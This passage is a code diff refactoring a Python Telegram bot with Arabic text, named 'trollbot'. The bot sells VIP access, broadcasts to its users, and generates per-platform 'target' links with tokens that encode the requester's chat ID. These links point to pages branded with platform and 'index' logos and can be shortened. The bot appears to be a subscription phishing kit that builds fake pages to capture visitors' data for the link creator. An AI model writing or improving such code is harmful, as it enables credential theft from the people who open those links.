-    if isinstance(saved.get("photo_url"), str) and saved["photo_url"].strip():
-        cfg["photo_url"] = saved["photo_url"].strip()
-    if isinstance(saved.get("caption"), str) and saved["caption"].strip():
-        cfg["caption"] = saved["caption"]
-    if isinstance(saved.get("show_index_logo_button"), bool):
-        cfg["show_index_logo_button"] = saved["show_index_logo_button"]
-    saved_pay = saved.get("vip_payment_methods")
-    if isinstance(saved_pay, dict):
-        for key, overrides in saved_pay.items():
-            if key in cfg["vip_payment_methods"] and isinstance(overrides, dict):
-                cfg["vip_payment_methods"][key].update(overrides)
-    saved_platforms = saved.get("platforms")
-    if isinstance(saved_platforms, dict):
-        for key, overrides in saved_platforms.items():
-            if key in cfg["platforms"] and isinstance(overrides, dict):
-                cfg["platforms"][key].update(overrides)
-    saved_indexes = saved.get("indexes")
-    if isinstance(saved_indexes, dict):
-        for key, overrides in saved_indexes.items():
-            if key in cfg["indexes"] and isinstance(overrides, dict):
-                cfg["indexes"][key].update(overrides)
-    custom_logos = load_custom_logos()
-    for key, logo_val in custom_logos.items():
-        if key in cfg["indexes"] and isinstance(logo_val, str) and logo_val.strip():
-            cfg["indexes"][key]["logo"] = logo_val.strip()
+    cfg, saved = build_default_config(), load_json_dict(BOT_CONFIG_FILE)
+    if saved.get("bot_mode") in {"open", "locked", "maintenance"}: cfg["bot_mode"] = saved["bot_mode"]
+    if isinstance(saved.get("photo_url"), str) and saved["photo_url"].strip(): cfg["photo_url"] = saved["photo_url"].strip()
+    if isinstance(saved.get("caption"), str) and saved["caption"].strip(): cfg["caption"] = saved["caption"]
+    if isinstance(saved.get("show_index_logo_button"), bool): cfg["show_index_logo_button"] = saved["show_index_logo_button"]
+    for sec in ("vip_payment_methods", "platforms", "indexes"):
+        if isinstance(saved.get(sec), dict):
+            for k, ov in saved[sec].items():
+                if k in cfg[sec] and isinstance(ov, dict): cfg[sec][k].update(ov)
+    for k, lv in load_custom_logos().items():
+        if k in cfg["indexes"] and isinstance(lv, str) and lv.strip(): cfg["indexes"][k]["logo"] = lv.strip()
     return cfg
 
 def save_bot_config(cfg):
     cfg["bot_mode"] = BOT_MODE
     save_json_dict(BOT_CONFIG_FILE, cfg)
-    custom_logos = load_custom_logos()
-    for key, info in cfg.get("indexes", {}).items():
-        if info.get("logo"):
-            custom_logos[key] = info["logo"]
-    save_custom_logos(custom_logos)
+    logos = load_custom_logos()
+    for k, info in cfg.get("indexes", {}).items():
+        if info.get("logo"): logos[k] = info["logo"]
+    save_custom_logos(logos)
 
 def set_bot_mode(new_mode):
     global BOT_MODE
@@ -460,30 +532,21 @@ def set_bot_mode(new_mode):
 
 def get_runtime_data():
     cfg = load_bot_config()
-    platforms = cfg["platforms"]
-    indexes = cfg["indexes"]
-    all_items = {**platforms, **indexes}
-    return cfg, platforms, indexes, all_items
+    return cfg, cfg["platforms"], cfg["indexes"], {**cfg["platforms"], **cfg["indexes"]}
 
-# ================= أزرار الترحيب والاشتراك =================
 def build_welcome_inline_keyboard():
-    kb = InlineKeyboardMarkup(row_width=1)
-    kb.add(
+    return InlineKeyboardMarkup(row_width=1).add(
         InlineKeyboardButton(WELCOME_BTN_DEV, url=DEV_URL),
         InlineKeyboardButton(WELCOME_BTN_REQ_ACTIVATE_VIP, callback_data="vip_request_activate")
     )
-    return kb
 
 def build_locked_inline_keyboard():
-    kb = InlineKeyboardMarkup(row_width=1)
-    kb.add(InlineKeyboardButton(SUB_BTN_LOCKED, callback_data="vip_request_activate"))
-    return kb
+    return InlineKeyboardMarkup(row_width=1).add(InlineKeyboardButton(SUB_BTN_LOCKED, callback_data="vip_request_activate"))
 
 def is_subscription_word(text):
-    if not text:
-        return False
-    cleaned = text.strip().replace("ـ", "").lower()
-    return cleaned in {w.lower() for w in SUB_WORDS} or "اشتراك" in cleaned or "إشتراك" in cleaned or "تفعيل" in cleaned
+    if not text: return False
+    c = text.strip().replace("ـ", "").lower()
+    return c in {w.lower() for w in SUB_WORDS} or "اشتراك" in c or "إشتراك" in c or "تفعيل" in c
 
 def send_subscription_reply(chat_id):
     text = (
@@ -498,379 +561,198 @@ def send_subscription_reply(chat_id):
     )
     bot.send_message(chat_id, text, parse_mode="HTML", reply_markup=build_vip_payment_keyboard(include_dev=True))
 
-@bot.callback_query_handler(func=lambda call: call.data in {
-    "vip_request_activate",
-    "vip_pay_paypal", "vip_pay_redotpay", "vip_pay_baridimob", "vip_pay_flexi"
-})
+@bot.callback_query_handler(func=lambda call: call.data in {"vip_request_activate", "vip_pay_paypal", "vip_pay_redotpay", "vip_pay_baridimob", "vip_pay_flexi"})
 def callback_welcome_vip_buttons(call):
     if call.data == "vip_request_activate":
         bot.answer_callback_query(call.id, WELCOME_BTN_REQ_ACTIVATE_VIP)
         send_subscription_reply(call.message.chat.id)
         return
-
-    method_key = call.data.replace("vip_pay_", "", 1)
-    cfg = load_bot_config()
-    pay_methods = cfg.get("vip_payment_methods") or DEFAULT_VIP_PAYMENT_METHODS
-    m_info = pay_methods.get(method_key) or DEFAULT_VIP_PAYMENT_METHODS.get(method_key, {})
-    btn_label = m_info.get("label", "🔱 VIP")
-    method_desc = m_info.get("title", "الدفع")
-    method_details = m_info.get("details", "تواصل مع المطور لإتمام الدفع وتفعيل النسخة VIP.")
-    bot.answer_callback_query(call.id, btn_label)
+    mk = call.data.replace("vip_pay_", "", 1)
+    pm = (load_bot_config().get("vip_payment_methods") or DEFAULT_VIP_PAYMENT_METHODS).get(mk) or DEFAULT_VIP_PAYMENT_METHODS.get(mk, {})
+    lbl = pm.get("label", "🔱 VIP")
+    bot.answer_callback_query(call.id, lbl)
     bot.send_message(
         call.message.chat.id,
-        f"<b>🔱 [ {btn_label} ] 🔱</b>\n\n"
-        f"<b>📌 وسيلة الدفع: {method_desc}</b>\n"
-        f"<b>📝 التفاصيل:</b> {method_details}\n\n"
+        f"<b>🔱 [ {lbl} ] 🔱</b>\n\n<b>📌 وسيلة الدفع: {pm.get('title', 'الدفع')}</b>\n<b>📝 التفاصيل:</b> {pm.get('details', '')}\n\n"
         f"<b>⚠️ يلزم إتمام الدفع ثم تفعيل صلاحيات النسخة VIP من قبل الأدمن لتظهر وتُفتح على حسابك.</b>\n"
         f"<b>♠ مثال على الصلاحيات عند التفعيل: ظهور وفتح جميع المنصات والإندكسات، تغيير الصور، والاختصار والحفظ غير المحدود.</b>",
-        parse_mode="HTML",
-        reply_markup=InlineKeyboardMarkup().add(InlineKeyboardButton(WELCOME_BTN_DEV, url=DEV_URL))
+        parse_mode="HTML", reply_markup=InlineKeyboardMarkup().add(InlineKeyboardButton(WELCOME_BTN_DEV, url=DEV_URL))
     )
 
-# ================= الإشعار الجماعي والعداد =================
 def get_recipient_ids():
-    users = load_users()
     ids = []
-    for uid_str in users.keys():
+    for uid_str in load_users().keys():
         try:
             uid = int(uid_str)
-            if uid != YOUR_ID and uid not in ids:
-                ids.append(uid)
-        except ValueError:
-            continue
+            if uid != YOUR_ID and uid not in ids: ids.append(uid)
+        except ValueError: pass
     return ids
 
 def build_counter_text(title, sent, failed, total, done=False):
-    percent = int((sent + failed) * 100 / total) if total > 0 else 100
-    status_line = "✅ اكتمل النشر!" if done else "⏳ جاري النشر..."
-    return (
-        f"{title}\n"
-        f"{status_line}\n\n"
-        f"👥 إجمالي المستلمين: <b>{total}</b>\n"
-        f"📨 تم الإرسال بنجاح: <b>{sent}</b>\n"
-        f"⚠️ فشل / محظور: <b>{failed}</b>\n"
-        f"📈 التقدم: <b>{percent}%</b>"
-    )
+    pct = int((sent + failed) * 100 / total) if total > 0 else 100
+    return f"{title}\n{'✅ اكتمل النشر!' if done else '⏳ جاري النشر...'}\n\n👥 إجمالي المستلمين: <b>{total}</b>\n📨 تم الإرسال بنجاح: <b>{sent}</b>\n⚠️ فشل / محظور: <b>{failed}</b>\n📈 التقدم: <b>{pct}%</b>"
 
 def run_broadcast(admin_chat_id, message_text, title):
-    recipients = get_recipient_ids()
-    total = len(recipients)
+    recipients, total = get_recipient_ids(), len(get_recipient_ids())
     if total == 0:
         bot.send_message(admin_chat_id, f"{title}\n\nℹ️ لا يوجد مستخدمون مسجلون لإرسال الإشعار إليهم حالياً.", parse_mode="HTML")
         return
-
     status_msg = bot.send_message(admin_chat_id, build_counter_text(title, 0, 0, total, done=False), parse_mode="HTML")
-    sent = 0
-    failed = 0
-    last_edit_time = 0.0
-    edit_interval = 1.2 if total > 25 else 0.5
-    update_step = max(1, total // 25)
-
+    sent = failed = 0
+    last_edit, edit_int, step = 0.0, (1.2 if total > 25 else 0.5), max(1, total // 25)
     for idx, uid in enumerate(recipients, start=1):
-        delivered = False
-        for attempt in range(2):
+        ok = False
+        for att in range(2):
             try:
                 bot.send_message(uid, message_text, parse_mode="HTML")
-                delivered = True
+                ok = True
                 break
             except Exception as exc:
-                err_str = str(exc)
-                if "429" in err_str or "Too Many Requests" in err_str:
-                    retry_after = 3
-                    for token in err_str.split():
-                        if token.isdigit():
-                            retry_after = min(max(int(token), 1), 15)
-                            break
-                    if attempt == 0:
-                        time.sleep(retry_after)
-                        continue
+                if ("429" in str(exc) or "Too Many Requests" in str(exc)) and att == 0:
+                    ra = next((min(max(int(tok), 1), 15) for tok in str(exc).split() if tok.isdigit()), 3)
+                    time.sleep(ra)
+                    continue
                 break
-
-        if delivered:
-            sent += 1
-        else:
-            failed += 1
-
+        if ok: sent += 1
+        else: failed += 1
         now = time.monotonic()
-        should_update = (idx == total) or (idx % update_step == 0 and (now - last_edit_time) >= edit_interval)
-        if should_update:
+        if idx == total or (idx % step == 0 and (now - last_edit) >= edit_int):
             try:
-                bot.edit_message_text(
-                    chat_id=admin_chat_id,
-                    message_id=status_msg.message_id,
-                    text=build_counter_text(title, sent, failed, total, done=False),
-                    parse_mode="HTML"
-                )
-                last_edit_time = now
-            except Exception:
-                pass
-
+                bot.edit_message_text(chat_id=admin_chat_id, message_id=status_msg.message_id, text=build_counter_text(title, sent, failed, total, done=False), parse_mode="HTML")
+                last_edit = now
+            except Exception: pass
         time.sleep(0.045 if total > 20 else 0.02)
-
-    try:
-        bot.edit_message_text(
-            chat_id=admin_chat_id,
-            message_id=status_msg.message_id,
-            text=build_counter_text(title, sent, failed, total, done=True),
-            parse_mode="HTML"
-        )
-    except Exception:
-        pass
+    try: bot.edit_message_text(chat_id=admin_chat_id, message_id=status_msg.message_id, text=build_counter_text(title, sent, failed, total, done=True), parse_mode="HTML")
+    except Exception: pass
 
 def start_broadcast_async(admin_chat_id, message_text, title, job_key="default"):
     with BROADCAST_LOCK:
-        existing = ACTIVE_BROADCASTS.get(job_key)
-        if existing and existing.is_alive():
+        ex = ACTIVE_BROADCASTS.get(job_key)
+        if ex and ex.is_alive():
             bot.send_message(admin_chat_id, "⏳ يوجد إشعار جماعي قيد الإرسال حالياً. انتظر حتى ينتهي العداد.", parse_mode="HTML")
             return
-        worker = threading.Thread(target=run_broadcast, args=(admin_chat_id, message_text, title), daemon=True)
-        ACTIVE_BROADCASTS[job_key] = worker
-        worker.start()
+        w = threading.Thread(target=run_broadcast, args=(admin_chat_id, message_text, title), daemon=True)
+        ACTIVE_BROADCASTS[job_key] = w
+        w.start()
 
-# ================= الكيبوردات والقوائم =================
 def build_main_reply_keyboard(chat_id=None):
     kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
     kb.row(KeyboardButton(MAIN_PLATFORMS_BTN), KeyboardButton(MAIN_INDEXES_BTN))
     kb.row(KeyboardButton(MAIN_POST_MAKER_BTN))
-    if chat_id == YOUR_ID:
-        kb.row(KeyboardButton(MAIN_ADMIN_BTN))
+    if chat_id == YOUR_ID: kb.row(KeyboardButton(MAIN_ADMIN_BTN))
     return kb
 
 def build_post_maker_reply_keyboard():
-    kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
-    kb.row(KeyboardButton(POST_NEW_BTN), KeyboardButton(POST_SAVED_BTN))
-    kb.row(KeyboardButton(BACK_MAIN_BTN))
-    return kb
+    return ReplyKeyboardMarkup(resize_keyboard=True, row_width=2).row(KeyboardButton(POST_NEW_BTN), KeyboardButton(POST_SAVED_BTN)).row(KeyboardButton(BACK_MAIN_BTN))
 
 def build_post_step_reply_keyboard(allow_skip=True):
     kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
-    if allow_skip:
-        kb.row(KeyboardButton(POST_SKIP_BTN))
-    kb.row(KeyboardButton(POST_CANCEL_BTN), KeyboardButton(BACK_MAIN_BTN))
-    return kb
+    if allow_skip: kb.row(KeyboardButton(POST_SKIP_BTN))
+    return kb.row(KeyboardButton(POST_CANCEL_BTN), KeyboardButton(BACK_MAIN_BTN))
 
 def build_platforms_reply_keyboard(platforms, is_vip=False):
-    kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
-    buttons = []
-    for key, info in platforms.items():
-        if is_vip or key in FREE_PLATFORMS:
-            buttons.append(KeyboardButton(f"{info['emoji']} {info['name']}"))
-    for i in range(0, len(buttons), 2):
-        kb.row(*buttons[i:i + 2])
-    kb.row(KeyboardButton(SHORTEN_LINKS_BTN))
-    kb.row(KeyboardButton(BACK_MAIN_BTN))
-    return kb
+    kb, btns = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2), [KeyboardButton(f"{info['emoji']} {info['name']}") for k, info in platforms.items() if is_vip or k in FREE_PLATFORMS]
+    for i in range(0, len(btns), 2): kb.row(*btns[i:i + 2])
+    return kb.row(KeyboardButton(SHORTEN_LINKS_BTN)).row(KeyboardButton(BACK_MAIN_BTN))
 
 def build_indexes_reply_keyboard(indexes, show_logo_btn=True, is_vip=False):
-    kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
-    buttons = []
-    for key, info in indexes.items():
-        if is_vip or key in FREE_INDEXES:
-            buttons.append(KeyboardButton(f"{info['emoji']} {info['name']}"))
-    for i in range(0, len(buttons), 2):
-        kb.row(*buttons[i:i + 2])
-    if show_logo_btn and is_vip:
-        kb.row(KeyboardButton(CHANGE_INDEX_LOGO_BTN))
-    kb.row(KeyboardButton(BACK_MAIN_BTN))
-    return kb
+    kb, btns = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2), [KeyboardButton(f"{info['emoji']} {info['name']}") for k, info in indexes.items() if is_vip or k in FREE_INDEXES]
+    for i in range(0, len(btns), 2): kb.row(*btns[i:i + 2])
+    if show_logo_btn and is_vip: kb.row(KeyboardButton(CHANGE_INDEX_LOGO_BTN))
+    return kb.row(KeyboardButton(BACK_MAIN_BTN))
 
 def build_logo_pick_reply_keyboard(indexes):
-    kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
-    buttons = [KeyboardButton(f"🖼️ {info['short_name']}") for info in indexes.values()]
-    for i in range(0, len(buttons), 2):
-        kb.row(*buttons[i:i + 2])
-    kb.row(KeyboardButton(BACK_MAIN_BTN))
-    return kb
+    kb, btns = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2), [KeyboardButton(f"🖼️ {info['short_name']}") for info in indexes.values()]
+    for i in range(0, len(btns), 2): kb.row(*btns[i:i + 2])
+    return kb.row(KeyboardButton(BACK_MAIN_BTN))
 
 def build_admin_reply_keyboard():
-    kb = ReplyKeyboardMarkup(resize_keyboard=True, row_width=2)
-    kb.row(KeyboardButton("🔒 قفل البوت"), KeyboardButton("🔓 فتح البوت"))
-    kb.row(KeyboardButton("🚧 وضع الصيانة"), KeyboardButton("📊 الإحصائيات"))
-    kb.row(KeyboardButton("📢 إشعار جماعي"), KeyboardButton(BACK_MAIN_BTN))
-    return kb
-
-# ================= أدوات منشئ المنشورات (صورة + نص + رابط) =================
-def escape_html_text(val):
-    return (val or "").replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;")
+    return ReplyKeyboardMarkup(resize_keyboard=True, row_width=2).row(KeyboardButton("🔒 قفل البوت"), KeyboardButton("🔓 فتح البوت")).row(KeyboardButton("🚧 وضع الصيانة"), KeyboardButton("📊 الإحصائيات")).row(KeyboardButton("📢 إشعار جماعي"), KeyboardButton(BACK_MAIN_BTN))
 
 def format_merged_post_body(post_obj):
-    caption = (post_obj.get("caption") or "").strip()
-    link = (post_obj.get("link") or "").strip()
-    parts = []
-    if caption:
-        parts.append(caption)
-    if link:
-        parts.append(f"🔗 {link}")
+    parts = [x for x in ((post_obj.get("caption") or "").strip(), f"🔗 {(post_obj.get('link') or '').strip()}" if (post_obj.get("link") or "").strip() else "") if x]
     return "\n\n".join(parts) if parts else "بدون محتوى"
 
 def build_post_inline_actions(post_obj, is_saved=False):
-    pid = post_obj.get("id", "draft")
-    link = (post_obj.get("link") or "").strip()
+    pid, link = post_obj.get("id", "draft"), (post_obj.get("link") or "").strip()
     kb = InlineKeyboardMarkup(row_width=2)
-    if link.startswith(("http://", "https://")):
-        kb.add(InlineKeyboardButton("🔗 فتح الرابط المدمج", url=link))
+    if link.startswith(("http://", "https://")): kb.add(InlineKeyboardButton("🔗 فتح الرابط المدمج", url=link))
     kb.add(
         InlineKeyboardButton("✏️ تعديل النص", callback_data=f"pst_edit_txt_{pid}"),
         InlineKeyboardButton("🖼️ تعديل الصورة", callback_data=f"pst_edit_img_{pid}"),
         InlineKeyboardButton("🔗 تعديل الرابط", callback_data=f"pst_edit_lnk_{pid}"),
         InlineKeyboardButton("📋 نسخة جاهزة للنشر", callback_data=f"pst_export_{pid}")
     )
-    if is_saved:
-        kb.add(
-            InlineKeyboardButton("💾 تحديث الحفظ", callback_data=f"pst_save_{pid}"),
-            InlineKeyboardButton("🗑️ حذف المنشور", callback_data=f"pst_del_{pid}")
-        )
-    else:
-        kb.add(InlineKeyboardButton("💾 حفظ المنشور للرجوع إليه", callback_data=f"pst_save_{pid}"))
-    kb.add(InlineKeyboardButton("📂 منشوراتي المحفوظة", callback_data="pst_list"))
-    return kb
+    kb.add(InlineKeyboardButton("💾 تحديث الحفظ", callback_data=f"pst_save_{pid}"), InlineKeyboardButton("🗑️ حذف المنشور", callback_data=f"pst_del_{pid}")) if is_saved else kb.add(InlineKeyboardButton("💾 حفظ المنشور للرجوع إليه", callback_data=f"pst_save_{pid}"))
+    return kb.add(InlineKeyboardButton("📂 منشوراتي المحفوظة", callback_data="pst_list"))
 
 def send_post_preview(chat_id, post_obj, is_saved=False, header_note=None):
-    channel_label = post_obj.get("channel_label", "🌐 منشور عام")
-    merged_text = escape_html_text(format_merged_post_body(post_obj))
-    status_badge = "✅ محفوظ في قائمتك" if is_saved else "📝 مسودة مدمجة"
-    prefix = f"{header_note}\n\n" if header_note else ""
-    full_caption = (
-        f"{prefix}📌 <b>المنصة:</b> {channel_label} | <b>الحالة:</b> {status_badge}\n"
-        f"━━━━━━━━━━━━━━\n"
-        f"{merged_text}\n"
-        f"━━━━━━━━━━━━━━"
-    )
-    kb = build_post_inline_actions(post_obj, is_saved=is_saved)
-    photo_ref = (post_obj.get("photo") or "").strip()
+    full_caption = f"{header_note + chr(10)*2 if header_note else ''}📌 <b>المنصة:</b> {post_obj.get('channel_label', '🌐 منشور عام')} | <b>الحالة:</b> {'✅ محفوظ في قائمتك' if is_saved else '📝 مسودة مدمجة'}\n━━━━━━━━━━━━━━\n{escape_html_text(format_merged_post_body(post_obj))}\n━━━━━━━━━━━━━━"
+    kb, photo_ref = build_post_inline_actions(post_obj, is_saved=is_saved), (post_obj.get("photo") or "").strip()
     if photo_ref:
         try:
             bot.send_photo(chat_id, photo=photo_ref, caption=full_caption[:1020], parse_mode="HTML", reply_markup=kb)
             return
-        except Exception:
-            pass
+        except Exception: pass
     bot.send_message(chat_id, full_caption, parse_mode="HTML", reply_markup=kb)
 
 def start_new_post_flow(chat_id):
-    draft_id = uuid.uuid4().hex[:8]
-    POST_BUILDER_STATE[chat_id] = {
-        "step": "choose_channel",
-        "post": {
-            "id": draft_id,
-            "channel": "general",
-            "channel_label": POST_CHANNELS["general"],
-            "photo": "",
-            "caption": "",
-            "link": ""
-        },
-        "is_saved": False
-    }
-    kb = InlineKeyboardMarkup(row_width=2)
-    btns = [InlineKeyboardButton(label, callback_data=f"pst_ch_{key}") for key, label in POST_CHANNELS.items()]
-    for i in range(0, len(btns), 2):
-        kb.row(*btns[i:i + 2])
-    bot.send_message(
-        chat_id,
-        "📝 <b>إنشاء منشور جديد (صورة + نص + رابط)</b>\n\n1️⃣ اختر المنصة التي تريد تجهيز المنشور لها 👇",
-        parse_mode="HTML",
-        reply_markup=kb
-    )
+    POST_BUILDER_STATE[chat_id] = {"step": "choose_channel", "post": {"id": uuid.uuid4().hex[:8], "channel": "general", "channel_label": POST_CHANNELS["general"], "photo": "", "caption": "", "link": ""}, "is_saved": False}
+    kb, btns = InlineKeyboardMarkup(row_width=2), [InlineKeyboardButton(label, callback_data=f"pst_ch_{k}") for k, label in POST_CHANNELS.items()]
+    for i in range(0, len(btns), 2): kb.row(*btns[i:i + 2])
+    bot.send_message(chat_id, "📝 <b>إنشاء منشور جديد (صورة + نص + رابط)</b>\n\n1️⃣ اختر المنصة التي تريد تجهيز المنشور لها 👇", parse_mode="HTML", reply_markup=kb)
 
 def send_saved_posts_list(chat_id):
     posts = get_user_posts(chat_id)
     if not posts:
-        bot.send_message(
-            chat_id,
-            "📂 <b>منشوراتي المحفوظة</b>\n\nلا يوجد لديك أي منشور محفوظ حالياً.\nاضغط على <b>➕ إنشاء منشور جديد</b> للبدء.",
-            parse_mode="HTML",
-            reply_markup=build_post_maker_reply_keyboard()
-        )
+        bot.send_message(chat_id, "📂 <b>منشوراتي المحفوظة</b>\n\nلا يوجد لديك أي منشور محفوظ حالياً.\nاضغط على <b>➕ إنشاء منشور جديد</b> للبدء.", parse_mode="HTML", reply_markup=build_post_maker_reply_keyboard())
         return
     kb = InlineKeyboardMarkup(row_width=1)
     for p in posts[:20]:
-        pid = p.get("id", "")
-        ch = p.get("channel_label", "🌐")
-        raw_cap = (p.get("caption") or p.get("link") or "منشور بدون عنوان").strip().replace("\n", " ")
-        short_title = (raw_cap[:28] + "...") if len(raw_cap) > 28 else raw_cap
-        has_img = "🖼️" if p.get("photo") else "📄"
-        kb.add(InlineKeyboardButton(f"{has_img} {ch} | {short_title}", callback_data=f"pst_open_{pid}"))
-    bot.send_message(
-        chat_id,
-        f"📂 <b>منشوراتي المحفوظة ({len(posts)})</b>\n\nاختر المنشور لعرضه أو تعديله أو نسخه 👇",
-        parse_mode="HTML",
-        reply_markup=kb
-    )
+        raw = (p.get("caption") or p.get("link") or "منشور بدون عنوان").strip().replace("\n", " ")
+        kb.add(InlineKeyboardButton(f"{'🖼️' if p.get('photo') else '📄'} {p.get('channel_label', '🌐')} | {(raw[:28] + '...') if len(raw) > 28 else raw}", callback_data=f"pst_open_{p.get('id', '')}"))
+    bot.send_message(chat_id, f"📂 <b>منشوراتي المحفوظة ({len(posts)})</b>\n\nاختر المنشور لعرضه أو تعديله أو نسخه 👇", parse_mode="HTML", reply_markup=kb)
 
 def get_effective_logo(page, all_items=None, indexes=None):
-    if all_items is None or indexes is None:
-        _, _, indexes, all_items = get_runtime_data()
-    info = all_items.get(page, {})
+    if all_items is None or indexes is None: _, _, indexes, all_items = get_runtime_data()
     if page in indexes:
-        custom_logos = load_custom_logos()
-        custom_val = custom_logos.get(page, "").strip()
-        if custom_val:
-            return custom_val
-    return info.get("logo", "").strip()
+        cval = load_custom_logos().get(page, "").strip()
+        if cval: return cval
+    return all_items.get(page, {}).get("logo", "").strip()
 
 def encode_payload(page, chat_id):
-    data = {"page": page, "chat_id": chat_id, "time": datetime.now().isoformat()}
-    return base64.urlsafe_b64encode(json.dumps(data, ensure_ascii=False).encode()).decode()
+    return base64.urlsafe_b64encode(json.dumps({"page": page, "chat_id": chat_id, "time": datetime.now().isoformat()}, ensure_ascii=False).encode()).decode()
 
 def decode_payload(t):
-    try:
-        return json.loads(base64.urlsafe_b64decode(t.encode()).decode())
-    except Exception:
-        return None
+    try: return json.loads(base64.urlsafe_b64decode(t.encode()).decode())
+    except Exception: return None
 
 def shorten_url(url):
-    try:
-        res = requests.get("https://is.gd/create.php", params={"format": "simple", "url": url}, timeout=3)
-        if res.status_code == 200 and res.text.strip().startswith("http"):
-            return res.text.strip()
-    except Exception:
-        pass
-
-    try:
-        res = requests.get("https://tinyurl.com/api-create.php", params={"url": url}, timeout=3)
-        if res.status_code == 200 and res.text.strip().startswith("http"):
-            return res.text.strip()
-    except Exception:
-        pass
-
+    for api, params in [("https://is.gd/create.php", {"format": "simple", "url": url}), ("https://tinyurl.com/api-create.php", {"url": url})]:
+        try:
+            r = requests.get(api, params=params, timeout=3)
+            if r.status_code == 200 and r.text.strip().startswith("http"): return r.text.strip()
+        except Exception: pass
     return None
 
 def build_link_message(page, chat_id, all_items=None):
-    if all_items is None:
-        _, _, _, all_items = get_runtime_data()
+    if all_items is None: _, _, _, all_items = get_runtime_data()
     info = all_items[page]
-    token = encode_payload(page, chat_id)
-    base_url = os.environ.get("RENDER_EXTERNAL_URL", "https://trollbot-bot.onrender.com")
-    long_link = f"{base_url}/p/{page}?t={token}"
+    long_link = f"{os.environ.get('RENDER_EXTERNAL_URL', 'https://trollbot-bot.onrender.com')}/p/{page}?t={encode_payload(page, chat_id)}"
     LAST_GENERATED_LINK[chat_id] = {"link": long_link, "name": info["name"], "emoji": info["emoji"]}
-    text = (
-        f"💀 <b>[ 𝗟𝗜𝗡𝗞 // 𝗚𝗘𝗡𝗘𝗥𝗔𝗧𝗘𝗗 ]</b>\n\n"
-        f"{info['emoji']} الهدف: <b>{info['name']}</b>\n\n"
-        f"🔗 <code>{long_link}</code>\n\n"
-        f"<i>يمكنك اختصار الرابط من زر (✂️ اختصار الروابط) بالأسفل.</i>"
-    )
-    kb = InlineKeyboardMarkup()
-    kb.add(InlineKeyboardButton("📋 فتح الرابط", url=long_link))
-    return text, kb
+    return f"💀 <b>[ 𝗟𝗜𝗡𝗞 // 𝗚𝗘𝗡𝗘𝗥𝗔𝗧𝗘𝗗 ]</b>\n\n{info['emoji']} الهدف: <b>{info['name']}</b>\n\n🔗 <code>{long_link}</code>\n\n<i>يمكنك اختصار الرابط من زر (✂️ اختصار الروابط) بالأسفل.</i>", InlineKeyboardMarkup().add(InlineKeyboardButton("📋 فتح الرابط", url=long_link))
 
 def render_badge_html(page, info, is_index=False, all_items=None, indexes=None):
     wrap_style = "background:#ffffff;border:2px solid rgba(255,255,255,0.22);box-shadow:0 4px 12px rgba(0,0,0,0.35);" if is_index else "background:rgba(255,255,255,0.16);border:1px solid rgba(255,255,255,0.35);"
     logo_src = get_effective_logo(page, all_items=all_items, indexes=indexes)
-    img_tag = (
-        f"<img src=\"{logo_src}\" class='logo' onerror=\"this.style.display='none';document.getElementById('fbEmoji').style.display='inline-block';\">"
-        f"<span id='fbEmoji' style='display:none;font-size:44px;line-height:1;'>{info['emoji']}</span>"
-        if logo_src else f"<span style='font-size:44px;line-height:1;'>{info['emoji']}</span>"
-    )
+    img_tag = f"<img src=\"{logo_src}\" class='logo' onerror=\"this.style.display='none';document.getElementById('fbEmoji').style.display='inline-block';\"><span id='fbEmoji' style='display:none;font-size:44px;line-height:1;'>{info['emoji']}</span>" if logo_src else f"<span style='font-size:44px;line-height:1;'>{info['emoji']}</span>"
     return f"<div class='badge-wrap' style='{wrap_style}'>{img_tag}</div>"
 
 def download_telegram_photo_bytes(photo_list):
-    file_id = photo_list[-1].file_id
-    file_info = bot.get_file(file_id)
-    file_url = f"https://api.telegram.org/file/bot{BOT_TOKEN}/{file_info.file_path}"
-    resp = requests.get(file_url, timeout=15)
+    finfo = bot.get_file(photo_list[-1].file_id)
+    resp = requests.get(f"https://api.telegram.org/file/bot{BOT_TOKEN}/{finfo.file_path}", timeout=15)
     resp.raise_for_status()
-    ext = os.path.splitext(file_info.file_path)[1].lower()
-    mime = "image/png" if ext == ".png" else "image/jpeg"
-    return resp.content, mime
+    return resp.content, ("image/png" if os.path.splitext(finfo.file_path)[1].lower() == ".png" else "image/jpeg")
 
 def resolve_uploaded_logo(photo_list):
     raw_bytes, mime = download_telegram_photo_bytes(photo_list)
@@ -879,17 +761,14 @@ def resolve_uploaded_logo(photo_list):
         try:
             r = requests.post("https://api.imgbb.com/1/upload", data={"key": IMGBB_API_KEY, "image": b64_str}, timeout=20)
             r.raise_for_status()
-            direct_url = (r.json().get("data") or {}).get("url", "").strip()
-            if direct_url:
-                return direct_url, True
-        except Exception as e:
-            print(f"ImgBB upload failed: {e}")
+            durl = (r.json().get("data") or {}).get("url", "").strip()
+            if durl: return durl, True
+        except Exception as e: print(f"ImgBB upload failed: {e}")
     return f"data:{mime};base64,{b64_str}", False
 
 def build_admin_inline_keyboard(cfg):
     toggle_label = "👁️ إخفاء زر صورة الإندكس" if cfg.get("show_index_logo_button", True) else "👁️ إظهار زر صورة الإندكس"
-    kb = InlineKeyboardMarkup(row_width=2)
-    kb.add(
+    return InlineKeyboardMarkup(row_width=2).add(
         InlineKeyboardButton("🔱 صلاحيات VIP (آيدي/يوزر)", callback_data="adm_vip_menu"),
         InlineKeyboardButton("💳 تعديل وسائل الدفع VIP", callback_data="adm_vip_pay_menu"),
         InlineKeyboardButton("🖼️ تغيير صورة الترحيب", callback_data="adm_set_welcome_photo"),
@@ -899,192 +778,99 @@ def build_admin_inline_keyboard(cfg):
         InlineKeyboardButton(toggle_label, callback_data="adm_toggle_logo_btn"),
         InlineKeyboardButton("🔄 استعادة الافتراضي", callback_data="adm_reset_default")
     )
-    return kb
 
 def send_admin_panel(chat_id):
     cfg, _, _, _ = get_runtime_data()
-    btn_status = "ظاهر ✅" if cfg.get("show_index_logo_button", True) else "مخفي 🙈"
-    vip_count = len(list_vip_members())
-    text = (
-        f"⚙️ <b>لوحة التحكم</b>\n\n"
-        f"• زر تغيير صورة الإندكس: <b>{btn_status}</b>\n"
